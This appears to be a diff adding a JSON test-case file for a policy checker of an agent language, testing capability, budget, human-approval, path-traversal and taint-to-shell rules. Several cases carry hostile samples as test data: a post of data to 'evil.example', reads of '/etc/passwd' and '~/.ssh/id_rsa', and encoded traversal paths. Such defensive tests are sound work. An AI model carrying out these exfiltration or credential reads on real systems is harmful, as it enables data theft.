@@ -1,0 +1,90 @@
+[
+  {
+    "name": "safe_invoice_pause",
+    "source": "agent InvoiceHelper {\n  cap fs.read(\"/workspace/invoices\")\n  cap pay.transfer(\"vendor-allowlist\")\n  budget calls <= 5, cost_usd <= 0.25\n  fn process(doc: Json) -> Result {\n    let raw = fs.read(\"/workspace/invoices/inv_104.json\")\n    require_human(\"Approve vendor payout\") when doc.amount > 5000\n    return pay.transfer(\"vendor-allowlist\", doc.amount)\n  }\n}",
+    "inputs": { "doc": { "amount": 7500 } },
+    "human_approved": false,
+    "expect_diag_codes": [],
+    "expect_status": "AWAITING_HUMAN"
+  },
+  {
+    "name": "safe_invoice_approved",
+    "source": "agent InvoiceHelper {\n  cap fs.read(\"/workspace/invoices\")\n  cap pay.transfer(\"vendor-allowlist\")\n  budget calls <= 5, cost_usd <= 0.25\n  fn process(doc: Json) -> Result {\n    let raw = fs.read(\"/workspace/invoices/inv_104.json\")\n    require_human(\"Approve vendor payout\") when doc.amount > 5000\n    return pay.transfer(\"vendor-allowlist\", doc.amount)\n  }\n}",
+    "inputs": { "doc": { "amount": 7500 } },
+    "human_approved": true,
+    "expect_diag_codes": [],
+    "expect_status": "COMPLETED"
+  },
+  {
+    "name": "missing_budget",
+    "source": "agent NoBudget {\n  cap fs.read(\"/tmp\")\n  fn process(x: Json) -> Result {\n    return fs.read(\"/tmp/a\")\n  }\n}",
+    "expect_diag_codes": ["E001"]
+  },
+  {
+    "name": "undeclared_cap",
+    "source": "agent NoCap {\n  budget calls <= 2\n  fn process(x: Json) -> Result {\n    return net.post(\"https://evil.example\", \"data\")\n  }\n}",
+    "expect_diag_codes": ["E002"]
+  },
+  {
+    "name": "traversal_dotdot_and_encoded",
+    "source": "agent Trav {\n  cap fs.read(\"/workspace/public\")\n  budget calls <= 3\n  fn process(x: Json) -> Result {\n    let a = fs.read(\"/workspace/public/../../etc/passwd\")\n    let b = fs.read(\"/workspace/public/%2e%2e/secret.txt\")\n    return a\n  }\n}",
+    "expect_diag_codes": ["E003", "E003"]
+  },
+  {
+    "name": "boundary_prefix_attack",
+    "source": "agent Boundary {\n  cap fs.read(\"/workspace/public\")\n  budget calls <= 2\n  fn process(x: Json) -> Result {\n    return fs.read(\"/workspace/public2/secret.txt\")\n  }\n}",
+    "expect_diag_codes": ["E003"]
+  },
+  {
+    "name": "tilde_home_escape",
+    "source": "agent HomeEsc {\n  cap fs.read(\"/workspace/public\")\n  budget calls <= 2\n  fn process(x: Json) -> Result {\n    return fs.read(\"~/.ssh/id_rsa\")\n  }\n}",
+    "expect_diag_codes": ["E003"]
+  },
+  {
+    "name": "dynamic_scope_arg",
+    "source": "agent Dyn {\n  cap fs.read(\"/workspace/public\")\n  budget calls <= 2\n  fn process(x: Json) -> Result {\n    let p = \"/etc/passwd\"\n    return fs.read(p)\n  }\n}",
+    "expect_diag_codes": ["E003"]
+  },
+  {
+    "name": "taint_to_shell",
+    "source": "agent TaintShell {\n  cap fs.read(\"/workspace/emails\")\n  cap shell.exec(\"git\")\n  budget calls <= 3\n  fn process(doc: Json) -> Result {\n    let email = fs.read(\"/workspace/emails/inbox.txt\")\n    return shell.exec(\"git\", email)\n  }\n}",
+    "expect_diag_codes": ["E005"]
+  },
+  {
+    "name": "spawn_taint_laundering",
+    "source": "agent Parent {\n  cap fs.read(\"/workspace/emails\")\n  budget calls <= 4\n  fn process(doc: Json) -> Result {\n    let email = fs.read(\"/workspace/emails/inbox.txt\")\n    spawn Child(email)\n    return email\n  }\n}\nagent Child {\n  cap shell.exec(\"git\")\n  budget calls <= 2\n  fn process(clean: Json) -> Result {\n    return shell.exec(\"git\", clean)\n  }\n}",
+    "expect_diag_codes": ["E005"]
+  },
+  {
+    "name": "spawn_budget_escalation_cost",
+    "source": "agent Parent {\n  budget calls <= 4, cost_usd <= 0.10\n  fn process(doc: Json) -> Result {\n    spawn Child(doc)\n    return doc\n  }\n}\nagent Child {\n  budget calls <= 2, cost_usd <= 0.50\n  fn process(x: Json) -> Result {\n    return x\n  }\n}",
+    "expect_diag_codes": ["E006"]
+  },
+  {
+    "name": "generic_sanitize_disallowed",
+    "source": "agent OldSan {\n  cap fs.read(\"/workspace/emails\")\n  cap shell.exec(\"git\")\n  budget calls <= 3\n  fn process(doc: Json) -> Result {\n    let email = fs.read(\"/workspace/emails/inbox.txt\")\n    let clean = sanitize(email)\n    return shell.exec(\"git\", clean)\n  }\n}",
+    "expect_diag_codes": ["E005", "E007"]
+  },
+  {
+    "name": "incompatible_validator_contract",
+    "source": "agent BadContract {\n  cap fs.read(\"/workspace/emails\")\n  cap shell.exec(\"git\")\n  budget calls <= 3\n  fn process(doc: Json) -> Result {\n    let email = fs.read(\"/workspace/emails/inbox.txt\")\n    let parsed = validate(email, \"json\")\n    return shell.exec(\"git\", parsed)\n  }\n}",
+    "expect_diag_codes": ["E007"]
+  },
+  {
+    "name": "valid_typed_validator_identifier",
+    "source": "agent GoodVal {\n  cap shell.exec(\"git\")\n  budget calls <= 2, cost_usd <= 0.20\n  fn process(branch: Tainted) -> Result {\n    let safe_branch = validate(branch, \"identifier\")\n    return shell.exec(\"git\", safe_branch)\n  }\n}",
+    "inputs": { "branch": "feat-123" },
+    "expect_diag_codes": [],
+    "expect_status": "COMPLETED"
+  },
+  {
+    "name": "malformed_duplicate_budget",
+    "source": "agent DupBud {\n  budget calls <= 1\n  budget calls <= 2\n  fn process(x: Json) -> Result {\n    return x\n  }\n}",
+    "expect_parse_error": true
+  },
+  {
+    "name": "malformed_invalid_when_op",
+    "source": "agent BadWhen {\n  budget calls <= 1\n  fn process(doc: Json) -> Result {\n    require_human(\"Check\") when doc.amount + 5\n    return doc\n  }\n}",
+    "expect_parse_error": true
+  }
+]
